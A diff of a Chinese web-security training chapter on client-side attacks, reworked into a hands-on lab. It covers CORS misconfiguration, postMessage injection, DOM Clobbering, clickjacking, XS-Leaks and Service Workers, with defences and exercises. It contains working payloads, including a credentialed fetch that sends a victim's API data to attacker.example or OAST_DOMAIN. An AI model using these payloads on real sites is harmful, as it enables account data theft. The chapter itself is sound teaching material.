@@ -1,159 +1,193 @@
 客户端侧攻击
 ========================================
 
-简介
+本节导学
 ----------------------------------------
-浏览器是 Web 应用的信任边界。服务端的漏洞通常表现为“数据被非预期读取或修改”，而客户端侧的问题往往表现为“浏览器替攻击者完成了跨域操作”或“页面上的可信来源被替换”。
+- 学完能做到：把"服务端看起来没漏洞"的站点，从浏览器一侧找出可被利用的点——跨域配置、跨窗口通信、跨站泄漏、点击劫持、前端持久化、供应链。
+- 前置知识：同源策略与 CORS（见 ``xss/sop``）、CSP 与 Cookie 属性（见 ``xss/mitigation``）。
+- 在真实工作中的位置：服务端的漏洞表现为"数据被非预期读取"，客户端侧的问题表现为"浏览器替攻击者完成了跨域操作"。后者常被评为中危，但组合起来能直接接管账号。
 
-同源策略、CSP、Cookie 属性的基础内容已经在 XSS 章节说明，本章补充近年来在实战中出现频率更高的几类问题：跨域配置错误、跨窗口通信、跨站泄漏、点击劫持、Service Worker 持久化以及前端供应链。
-
-CORS 配置错误
+原理
 ----------------------------------------
-CORS 的价值在于“在默认拒绝的前提下，由服务端显式放行跨域读取”。它保护的是响应读取，因此配置错误意味着任意站点可以读取接口数据。
+浏览器是 Web 应用的信任边界。它替用户自动携带 Cookie、自动跟随重定向、自动执行页面里的脚本。
+只要能让受害者的浏览器"按你的意图"发一次请求、读一次响应、嵌一次页面，你就不需要碰到服务端。
 
-常见错误配置：
+类比：浏览器是替你办手续的助理。你签过一次授权，助理就记住了；任何拿着你的名片来的人，助理都会照办。客户端侧攻击找的就是"助理会照办但你不希望它照办"的地方。
 
-- 反射 ``Origin`` 头并且同时返回 ``Access-Control-Allow-Credentials: true``
-- 允许 ``Origin: null``（沙箱 iframe、``file://``、``data:`` 均可构造 null）
-- 信任所有子域，而某个子域存在子域接管或 XSS
-- 用 ``startsWith`` / ``endsWith`` / 正则做白名单判断，可被 ``evilexample.com``、``example.com.evil.com`` 绕过
-- 只校验前缀：``https://example.com`` 与 ``https://example.com.attacker.net``
-- 预检通过了但实际请求又放宽，或 ``Access-Control-Allow-Methods`` 包含危险方法
+因果链：
 
-利用示意（攻击者页面）：
+1. 服务器信任"来自浏览器的请求"，而浏览器会自动带上凭据。
+2. 服务端或前端把某个跨域限制配宽（CORS 反射 Origin、``postMessage`` 不校验来源）。
+3. 攻击者页面因此能读到跨域响应，或向目标窗口注入消息。
+4. 读到的数据被带外发送，注入的消息被目标页面当作内部指令执行。
+
+一句话判据：客户端侧问题的价值，取决于"攻击者页面能否让目标浏览器替它读或写"。能读就是数据泄露，能写就是操作冒用。
+
+分类与判断
+----------------------------------------
+按被破坏的机制分五类，判据是"哪条浏览器边界被绕开"：
+
+- CORS 配置错误：绕开"跨源读"限制。判据是反射 ``Origin`` 且允许凭据。
+- 跨窗口通信：绕开"窗口隔离"。判据是接收端不校验 ``event.origin``，或发送端用 ``targetOrigin: *``。
+- DOM Clobbering：绕开"脚本逻辑"。判据是注入的 ``id``/``name`` 覆盖了脚本预期的全局变量。
+- 跨站泄漏（XS-Leaks）：不读响应，靠侧信道推断状态。判据是页面可被嵌套且存在可观测差异。
+- 点击劫持 / 前端持久化：绕开"用户意图"与"会话生命周期"。判据是没有 ``frame-ancestors``，或 Service Worker 可注册。
+
+前置知识速查
+----------------------------------------
+CORS 的关键在于"允许凭据"这一项，缺了它跨域读只对公开接口有效：
 
 ::
 
-    fetch("https://api.example.com/v1/me", {
-      method: "GET",
-      credentials: "include"
-    })
-    .then(r => r.text())
-    .then(t => fetch("https://attacker.example/collect?d=" + encodeURIComponent(t)));
+    Access-Control-Allow-Origin: http://ATTACKER_HOST
+    Access-Control-Allow-Credentials: true
+    # 上面两条同时出现 = 任意站点可读登录态数据
 
-判断要点：只有在“允许凭据”的情况下，跨域读取才有实际危害；单纯放行 ``*`` 通常只影响公开接口，但仍可能泄露内部字段。
-
-postMessage
-----------------------------------------
-``postMessage`` 是跨窗口通信的原语，风险来自两端：
-
-- 发送端使用 ``targetOrigin: "*"``，消息内容（含令牌、用户信息）被任意窗口截获
-- 接收端不校验 ``event.origin``，任意页面通过 iframe 或 window.open 注入消息
-- 接收端把消息内容直接交给 ``eval``、``innerHTML``、``location``、``postMessage`` 二次转发
-- 消息类型未做白名单，导致“内部消息”可被外部伪造触发
+``postMessage`` 的两端都可能出问题：
 
 ::
 
-    // 危险写法
-    window.addEventListener("message", function (e) {
-        eval(e.data);            // 直接执行
-        document.body.innerHTML = e.data;   // 直接插入
+    // 危险：不校验来源，直接执行
+    window.addEventListener("message", e => { eval(e.data); });
+
+    // 相对安全：先校验来源，再按类型白名单处理
+    window.addEventListener("message", e => {
+      if (e.origin !== "https://app.example.com") return;
+      if (e.data && e.data.type === "resize") { /* 白名单处理 */ }
     });
 
-    // 相对安全的写法
-    window.addEventListener("message", function (e) {
-        if (e.origin !== "https://app.example.com") return;
-        if (e.data && e.data.type === "resize") { /* 白名单处理 */ }
-    });
-
-测试方法：在页面中 hook ``postMessage`` 与 ``message`` 事件，观察消息格式；构造恶意页面加载目标 iframe，向目标窗口发送篡改后的消息。
-
-DOM Clobbering
-----------------------------------------
-DOM Clobbering 利用 HTML 中 ``id`` 与 ``name`` 会生成全局变量这一特性，覆盖脚本预期的变量，使逻辑分支被改变。
+点击劫持与嵌套控制，两个头谁先谁后：
 
 ::
 
-    <!-- 页面允许注入部分 HTML 时 -->
-    <form id="config"><input name="apiBase" value="https://attacker.example"></form>
-    <img name="CONFIG_ENDPOINT" src="https://attacker.example">
+    Content-Security-Policy: frame-ancestors 'self'     # 优先
+    X-Frame-Options: DENY                               # 兼容旧浏览器
+
+环境准备
+----------------------------------------
+准备两个不同端口的本地站点，一个当"受害者"，一个当"攻击者页面"：
+
+::
+
+    docker run -d --name victim -p 8001:80 vulnerables/web-dvwa
+    docker run -d --name attacker -p 8002:80 nginx:alpine
+    # 8002 放攻击者 HTML；两个端口不同即不同源
+
+分步实操
+----------------------------------------
+Step 1：测 CORS 是否反射 Origin
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：带一个外部 ``Origin`` 请求，看服务端是否照抄回来。
+
+::
+
+    curl -s -I -H "Origin: http://ATTACKER_HOST" http://TARGET/api/me | grep -i "access-control"
+    应看到（危险）：Access-Control-Allow-Origin: http://ATTACKER_HOST
+                     Access-Control-Allow-Credentials: true
+
+怎么判读：两条同时出现即成立。再试 ``Origin: null``（沙箱 iframe、``data:`` 都能构造 null），以及子域变体。校验用 ``startsWith``/``endsWith`` 时，``example.com.attacker.net`` 与 ``evilexample.com`` 都能过。
+
+Step 2：用攻击者页面读走数据
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：把刚才的结论落成一个最小利用页。
+
+::
 
     <script>
-      // 原本预期 CONFIG_ENDPOINT 来自配置对象
-      if (window.CONFIG_ENDPOINT) { fetch(window.CONFIG_ENDPOINT); }
+    fetch("http://TARGET/api/me", {credentials: "include"})
+      .then(r => r.text())
+      .then(t => fetch("http://OAST_DOMAIN/collect?d=" + encodeURIComponent(t)));
     </script>
+    应看到：OAST_DOMAIN 收到包含受害者资料的回连请求
 
-常见影响：绕过前端校验、改写脚本加载地址、让第三方库取到错误 DOM 节点。缓解方式是使用 ``document.getElementById`` 与显式命名空间，配合严格的 HTML 净化与 CSP。
+怎么判读：只有"允许凭据"时这个页面才读得到数据。返回 CORS 错误说明放行不成立，回到 Step 1 确认头是否只对某些路径生效。
 
-XS-Leaks
+Step 3：postMessage 注入
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：在自己的页面里嵌目标 iframe，向它发消息，看是否被执行。
+
+::
+
+    <iframe src="http://TARGET/page" id="f"></iframe>
+    <script>
+    setTimeout(() => {
+      document.getElementById("f").contentWindow.postMessage("<img src=x onerror=alert(1)>", "*");
+    }, 2000);
+    </script>
+    应看到：目标页面里弹出 alert，或 DOM 中出现该 img 节点
+
+怎么判读：先 hook 目标的 ``message`` 监听（在控制台重写 ``addEventListener``）观察消息格式，再按格式构造。判据是目标没有校验 ``event.origin``，或校验了但可以被 ``data:``、``about:blank``、同站子域绕过。
+
+Step 4：DOM Clobbering
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：在允许注入 HTML 的位置，用 ``id``/``name`` 覆盖脚本预期的变量。
+
+::
+
+    <form id="config"><input name="apiBase" value="https://ATTACKER_HOST"></form>
+    <img name="CONFIG_ENDPOINT" src="https://ATTACKER_HOST">
+    <script>
+      if (window.CONFIG_ENDPOINT) { fetch(window.CONFIG_ENDPOINT); }   // 取到了攻击者地址
+    </script>
+    应看到：请求发往 ATTACKER_HOST
+
+怎么判读：判据是脚本用全局变量名直接访问配置，而不是 ``document.getElementById``。影响包括绕过前端校验、改写脚本加载地址、让第三方库取到错误 DOM 节点。
+
+Step 5：点击劫持
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：用透明 iframe 覆盖诱导页，让点击落在目标的关键操作上。
+
+::
+
+    <style>iframe{opacity:0.01;position:absolute;top:0;left:0;width:100%;height:100%}</style>
+    <iframe src="http://TARGET/settings"></iframe>
+    <button style="position:absolute;top:40%;left:30%">领取奖励</button>
+    应看到：用户点击"领取奖励"时实际点到了目标页的保存按钮
+
+怎么判读：目标页面可被嵌套即成立。判据是响应头里既没有 ``frame-ancestors`` 也没有 ``X-Frame-Options``。拖拽劫持与双击劫持是同一思路的变体。
+
+Step 6：XS-Leaks 与 Service Worker
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：确认侧信道可观测性，以及前端能否持久化。
+
+::
+
+    # 侧信道：靠 onload/onerror、frame 数量、缓存命中推断状态
+    <iframe src="http://TARGET/private" onload="fetch('http://OAST_DOMAIN/hit')"></iframe>
+    # 前端持久化：能否注册 Service Worker
+    navigator.serviceWorker.register('/sw.js', {scope: '/'});
+    应看到：OAST_DOMAIN 收到 hit（说明 iframe 可加载）；SW 注册成功后可拦截作用域内请求
+
+怎么判读：XS-Leaks 单点危害有限，用于判断"是否登录""是否存在某条记录"时有价值。SW 一旦注册即形成持久化，检查 ``/sw.js`` 是否可控、作用域是否过宽。
+
+验证与判读
 ----------------------------------------
-XS-Leaks（跨站泄漏）不依赖跨域读取响应内容，而是通过浏览器的“侧信道”推断状态，例如：
+成功判据：攻击者页面读到了跨域数据，或目标窗口执行了注入的消息，或点击被转嫁到关键操作，或侧信道能稳定区分两种状态。
 
-- 请求是否成功（onload / onerror、资源加载耗时）
-- 响应是否命中缓存（``performance`` 计时、``Cache API``、frame 数量）
-- 页面是否被嵌套（``window.length``、frame counting）
-- 重定向与 COOP 行为差异
-- 错误页与正常页的渲染差异（图片尺寸、滚动条）
+失败时先查三件事：响应头是否真的放行（用 ``curl -I`` 看，不看浏览器缓存）；``SameSite`` 是否挡住了跨站携带（``Lax`` 会挡住跨站 POST）；页面是否被 ``frame-ancestors`` 或沙箱属性限制。
 
-典型场景：判断受害者是否登录某站点、是否属于某个组织、某条记录是否存在。这类问题单点危害有限，但与业务逻辑结合（例如探测管理员是否在线、是否存在某条订单）时价值很高。
-
-防御依赖一组浏览器机制：
-
-- ``Cross-Origin-Opener-Policy: same-origin``
-- ``Cross-Origin-Resource-Policy: same-origin``（或 ``same-site``）
-- ``Cross-Origin-Embedder-Policy: require-corp``
-- ``Cache-Control: no-store`` 用于敏感页面
-- 敏感接口使用 POST 并校验 CSRF 令牌，避免“可探测的 GET”
-
-点击劫持
+常见坑
 ----------------------------------------
-攻击者用透明 iframe 覆盖在诱导性页面上，使用户的点击落在目标站点的危险操作上。
+- 只看 ``Access-Control-Allow-Origin: *`` 就下结论。没有 ``Allow-Credentials: true`` 时读不到登录态数据。
+- 忽略 ``Vary: Origin``。缺失会让缓存把 A 站的放行结果返给 B 站，这类问题比反射更隐蔽。
+- 在控制台里测 postMessage。必须在真实跨窗口场景里测，控制台环境会掩盖 origin 差异。
+- 把 DOM Clobbering 当成 XSS。它不执行脚本，改变的是脚本逻辑，报告要写清影响。
+- 忘了前端供应链。无 ``integrity`` 的 CDN 脚本与有完整 DOM 权限的客服 SDK，等同 XSS 能力。
 
-- 基础利用：``<iframe src="https://target.example/settings" style="opacity:0.01">`` 叠加按钮
-- 拖拽劫持：诱导用户把一段文本拖入隐藏 iframe 的输入框
-- 双击劫持：快速双击导致选中内容被提交
-- frame busting 绕过：``sandbox="allow-forms allow-scripts"``、``X-Frame-Options`` 大小写与多值处理缺陷
-
-防御：
-
-- ``Content-Security-Policy: frame-ancestors 'self'``\ （优先）
-- ``X-Frame-Options: DENY``\ （兼容旧浏览器）
-- 关键操作二次确认、验证码、CSRF 令牌
-- 敏感操作页面禁止被嵌套（包括同站不同子域）
-
-Service Worker 与缓存
+练习
 ----------------------------------------
-Service Worker 一旦注册成功，可以拦截作用域内的全部请求，形成持久化能力：
+1. 用 ``curl -I`` 判断三个站点的 CORS 配置，各给一条结论与证据头。
+2. 复现一次反射 ``Origin`` 且允许凭据的跨域读取，把带外收到的数据记录下来。
+3. 写一个只响应特定 ``type`` 的 ``message`` 处理函数，并说明它挡住了哪些攻击。
+4. 综合题：目标无 ``frame-ancestors``、``X-Frame-Options`` 缺失、敏感操作用 GET 触发、页面可被嵌套。设计一条点击劫持链，并说明为什么 GET 触发让危害更大。
 
-- XSS 后注册 SW，即使用户离开页面仍能劫持后续请求
-- 缓存投毒：把恶意响应写入 Cache Storage，后续正常访问读到被污染内容
-- 通过 ``importScripts`` 加载第三方脚本，形成供应链入口
-- SW 更新机制被滥用，长期维持控制
-
-排查要点：检查 ``/sw.js``、``/service-worker.js`` 是否可控，注册作用域是否过宽，更新策略是否强制校验完整性。
-
-客户端存储与凭据
+小结
 ----------------------------------------
-- ``localStorage`` / ``sessionStorage``：任意 XSS 可直接读取，不适合存放长期令牌
-- ``IndexedDB``：数据量大、易被忽略，可能残留敏感数据
-- Cookie 属性：``HttpOnly``、``Secure``、``SameSite``、``__Host-`` 前缀、``Domain`` 过宽
-- 前端加密：把密钥放在前端等于没有加密，只能提高逆向成本
-- 自动填充与密码管理器：错误域名匹配会导致凭据泄露
-
-前端供应链
-----------------------------------------
-- 第三方 CDN 脚本未加 SRI（``integrity``），CDN 被劫持即可执行任意代码
-- npm 依赖投毒：typosquatting、依赖混淆、``postinstall`` 脚本
-- 已废弃的 polyfill 服务被第三方接管
-- 统计、客服、客服 SDK 拥有完整 DOM 权限，等同 XSS 能力
-- 构建产物中的 sourcemap 泄露内部接口与注释
-
-防御建议：固定版本与哈希、启用 SRI、限制第三方脚本的作用域、使用 CSP 的 ``script-src`` 白名单、定期审计依赖。
-
-测试清单
-----------------------------------------
-- 检查所有响应头中的 CORS 配置，尝试 ``Origin: null`` 与子域变体
-- 枚举页面中的 ``postMessage`` 收发点，构造跨窗口注入
-- 尝试在可控注入点做 DOM Clobbering，观察前端逻辑变化
-- 对敏感页面测试嵌套（``X-Frame-Options`` / ``frame-ancestors`` 缺失）
-- 测试敏感接口是否可用 GET 触发、是否命中缓存、是否有可观测的时序差异
-- 检查 Service Worker 注册路径与作用域
-- 检查前端存储中的令牌与敏感数据
-- 检查第三方脚本与依赖版本
+客户端侧问题都是"浏览器替攻击者读或写"；判类看被绕开的边界；验证先看响应头，再在真实跨窗口场景里复现。
 
 参考链接
 ----------------------------------------
-- `PortSwigger CORS <https://portswigger.net/web-security/cors>`_
-- `PortSwigger Clickjacking <https://portswigger.net/web-security/clickjacking>`_
+- `PortSwigger: CORS <https://portswigger.net/web-security/cors>`_
+- `PortSwigger: Clickjacking <https://portswigger.net/web-security/clickjacking>`_
 - `XS-Leaks Wiki <https://xsleaks.dev/>`_
-- `OWASP DOM Clobbering Prevention <https://cheatsheetseries.owasp.org/>`_
+- `MDN: postMessage <https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage>`_
